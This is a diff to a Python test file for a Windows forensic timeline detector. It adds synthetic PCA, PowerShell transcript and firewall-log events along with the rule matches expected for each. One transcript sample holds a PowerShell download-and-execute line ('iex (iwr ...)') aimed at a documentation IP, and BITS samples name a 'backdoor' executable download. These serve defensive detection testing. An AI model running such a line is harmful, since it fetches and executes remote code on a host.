@@ -107,6 +107,47 @@ def lnk(rel, kind="target_times", path="C:\\Users\\bob\\AppData\\Local\\Temp\\u.
             "lnk": {"kind": kind, "local_path": path, "arguments": "-q", "macb": "MA.B", "times": ["accessed", "created", "modified"]}}
 
 
+def pca(kind="app_launch", path="C:\\Users\\bob\\Downloads\\tool.exe"):
+    N[0] += 1
+    body = {"kind": kind, "file": "PcaAppLaunchDic" if kind == "app_launch" else "PcaGeneralDb",
+            "path": path, "time_text": "2026-01-02 03:04:05.123"}
+    if kind == "general_db":
+        body.update({"run_status": "2", "description": "tool", "vendor": "x", "version": "1.0",
+                     "program_id": "0006", "exit_code": "Abnormal process exit with code 0x2"})
+    rel = "C/Windows/appcompat/pca/" + ("PcaAppLaunchDic.txt" if kind == "app_launch" else "PcaGeneralDb0.txt")
+    return {"wlp_schema": "wlp.timeline.event/1", "time": {**TIME, "raw": "2026-01-02 03:04:05.123", "field": "pca.last_launch"},
+            "source": {"source_id": "wlp-src-pca", "relative_path": rel, "evidence_instance": "synthetic", "artifact": "pca"},
+            "locator": {"file_offset": 0, "line": N[0], "item": N[0]}, "pca": body}
+
+
+def transcript(kind="command_start", prompts=("PS C:\\> whoami",)):
+    N[0] += 1
+    body = {"kind": kind, "session": 1, "username": "EXAMPLE\\alice", "runas_user": "EXAMPLE\\alice", "configuration_name": None,
+            "machine": "WKS7 (Microsoft Windows NT 10.0.19045.0)",
+            "host_application": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "process_id": "4242"}
+    if kind != "transcript_end":
+        body["output"] = {"lines": len(prompts), "first_line": 20, "last_line": 19 + len(prompts),
+                          "prompt_lines_total": len(prompts), "prompt_lines": list(prompts)}
+    return {"wlp_schema": "wlp.timeline.event/1", "time": {**TIME, "raw": "20260102030405", "field": "powershell_transcript.%s_time" % kind},
+            "source": {"source_id": "wlp-src-pst", "relative_path": "C/Users/alice/Documents/PowerShell_transcript.WKS7.x.20260102030405.txt",
+                       "evidence_instance": "synthetic", "artifact": "powershell_transcript"},
+            "locator": {"file_offset": 64, "line": N[0], "item": N[0]}, "powershell_transcript": body}
+
+
+def fwlog(action="DROP", pid=None):
+    N[0] += 1
+    rec = {"date": "2026-01-02", "time": "03:04:05", "action": action, "protocol": "TCP", "src_ip": "198.51.100.7",
+           "dst_ip": "10.0.0.7", "src_port": "50123", "dst_port": "445", "size": "52", "path": "RECEIVE"}
+    if pid is not None:
+        rec["pid"] = pid
+    return {"wlp_schema": "wlp.timeline.event/1", "time": {**TIME, "raw": "2026-01-02 03:04:05", "field": "firewall.date_time"},
+            "source": {"source_id": "wlp-src-fw", "relative_path": "C/Windows/System32/LogFiles/Firewall/pfirewall.log",
+                       "evidence_instance": "synthetic", "artifact": "firewall_log"},
+            "locator": {"file_offset": 200, "line": N[0], "item": N[0]},
+            "firewall_log": {"kind": "connection", "action": action, "record": rec, "time_format": "Local",
+                             "fields_declared": True, "version": "1.5"}}
+
+
 CASES = []
 
 
@@ -155,6 +196,12 @@ case("Prefetch last run", prefetch(), ["execution.prefetch_run"])
 case("Prefetch earlier run (slot 7)", prefetch(slot=7), ["execution.prefetch_run"])
 case("Prefetch volume creation time", prefetch(kind="volume_created"), [], ["execution.prefetch_run"],
      "when the volume was formatted, not when the program ran")
+
+case("PCA launch dictionary entry", pca(), ["execution.pca_app_launch"])
+case("PCA general database line (an application exit)", pca(kind="general_db"), [], ["execution.pca_app_launch"],
+     "PcaGeneralDb lines are compatibility errors and exits; no public source gives their columns")
+case("$MFT record of PcaAppLaunchDic.txt", mft("\\Windows\\appcompat\\pca\\PcaAppLaunchDic.txt"), [], ["execution.pca_app_launch"],
+     "the file's own $MFT record is not a launch")
 
 # ---------------- logon ----------------
 case("4624 interactive", evtx(SEC, 4624, LOGON + [("LogonType", "2")]), ["logon.success"])
@@ -413,6 +460,13 @@ case("Sysmon 1 powershell parent only", evtx(SYSMON, 1, [("Image", "C:\\Windows\
 case("Sysmon 7 image loaded powershell.exe", evtx(SYSMON, 7, [("Image", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe")]), [],
      ["powershell.process_created_sysmon"], "event 7 is image load")
 
+case("Transcript command start with a prompt line", transcript(), ["powershell.transcript_command"])
+case("Transcript start (no invocation header)", transcript(kind="transcript_start", prompts=("PS C:\\> iex (iwr http://198.51.100.7/a)",)),
+     ["powershell.transcript_command"])
+case("Transcript end", transcript(kind="transcript_end"), [], ["powershell.transcript_command"], "the end marker runs no command")
+case("Transcript file in USN", usn("\\Users\\alice\\Documents\\PowerShell_transcript.WKS7.x.20260102030405.txt"), [],
+     ["powershell.transcript_command"], "a file-system record of the transcript is not its content")
+
 # ---------------- network ----------------
 WFP = [("ProcessID", "4"), ("Application", "System"), ("Direction", "%%14592"), ("SourceAddress", "10.0.0.9"), ("SourcePort", "445"),
        ("DestAddress", "10.0.0.7"), ("DestPort", "51000"), ("Protocol", "6")]
@@ -430,6 +484,10 @@ case("BITS 59 transfer started", evtx(BITS, 59, [("name", "backdoor"), ("url", "
      ["network.bits_transfer"])
 case("BITS 60 transfer stopped", evtx(BITS, 60, [("name", "backdoor"), ("url", "http://198.51.100.7/a.exe"), ("hr", "0")]), ["network.bits_transfer"])
 case("BITS 61 transfer error", evtx(BITS, 61, [("url", "http://x")]), [], ["network.bits_transfer"])
+case("Firewall log DROP", fwlog(), ["network.firewall_log_connection"])
+case("Firewall log ALLOW with pid", fwlog("ALLOW", pid="4"), ["network.firewall_log_connection"])
+case("5156 for the same connection", evtx(SEC, 5156, WFP), ["network.wfp_connection_permitted"], ["network.firewall_log_connection"],
+     "the Filtering Platform audit event is its own rule, not a firewall log line")
 
 if __name__ == "__main__":
     # bytes, so the output is UTF-8 with \n line ends on every platform
